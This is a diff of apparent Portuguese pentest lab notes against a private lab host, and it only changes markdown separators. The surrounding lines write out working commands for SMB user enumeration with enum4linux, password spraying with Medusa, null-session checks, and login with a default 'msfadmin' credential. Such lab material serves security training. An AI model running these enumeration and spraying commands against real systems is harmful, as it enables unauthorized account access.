@@ -135,17 +135,17 @@ enum4linux -a 192.168.56.102 | tee docs/resultados/enum4_alvo_output.txt
 userlist:
 enum4linux -U 192.168.56.102 | grep -i "user:" | cut -d '[' -f 2 | cut -d ']' -f 1 | tee wordlists/usuarios_alvo.txt
 ```
----
+-
 	- Password Spraying via Medusa:
 ```
 medusa -h 192.168.56.102 -U wordlists/usuarios_alvo.txt -P wordlists/senhas_fracas.txt -M smbnt -t 2 | tee docs/resultados/spray_output.txt
 ```
----
+-
 	- Testando acesso anonimo(nulidade) via smbclient:
 ```
 smbclient -L "//192.168.56.102" -N | tee docs/resultados/smb_null.txt
 ```
----
+-
 	- Testando acesso autenticado via smbclient:
 ```
 echo "msfadmin" | smbclient -L "//192.168.56.102" -U "msfadmin" | tee docs/resultados/smb_msfadmin.txt
